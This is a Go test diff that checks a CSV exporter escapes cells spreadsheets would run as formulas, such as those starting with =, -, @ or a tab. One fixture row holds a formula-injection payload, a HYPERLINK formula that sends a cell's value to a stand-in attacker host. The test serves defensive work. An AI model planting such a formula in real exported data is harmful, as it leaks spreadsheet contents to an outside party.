@@ -132,6 +132,32 @@ func TestEditCellInGrid(t *testing.T) {
 	}
 }
 
+// What a spreadsheet would run as a formula is exported as text.
+func TestCSVFormulas(t *testing.T) {
+	type entry struct{ note, amount, sum string }
+	rows := []entry{
+		{"=HYPERLINK(\"http://evil.example?\"&A1)", "-12,50", "=B2*2"},
+		{"+5511999990000", "+3.5", "=B3*2"},
+		{"-1+1", "-", "=B4*2"},
+		{"@SUM(A1)", "1-2", "=B5*2"},
+		{"\tTab", "", "=B6*2"},
+	}
+	got := ui.CSVWith(";", rows,
+		ui.CSVColumn[entry]{Title: "=Note", Value: func(e entry) string { return e.note }},
+		ui.CSVColumn[entry]{Title: "Amount", Value: func(e entry) string { return e.amount }},
+		ui.CSVColumn[entry]{Title: "Double", Value: func(e entry) string { return e.sum }, Raw: true},
+	)
+	want := "'=Note;Amount;Double\r\n" +
+		"\"'=HYPERLINK(\"\"http://evil.example?\"\"&A1)\";-12,50;=B2*2\r\n" +
+		"+5511999990000;+3.5;=B3*2\r\n" +
+		"'-1+1;'-;=B4*2\r\n" +
+		"'@SUM(A1);1-2;=B5*2\r\n" +
+		"'\tTab;;=B6*2\r\n"
+	if got != want {
+		t.Fatalf("CSV:\n got %q\nwant %q", got, want)
+	}
+}
+
 func TestCSV(t *testing.T) {
 	type item struct {
 		Name string
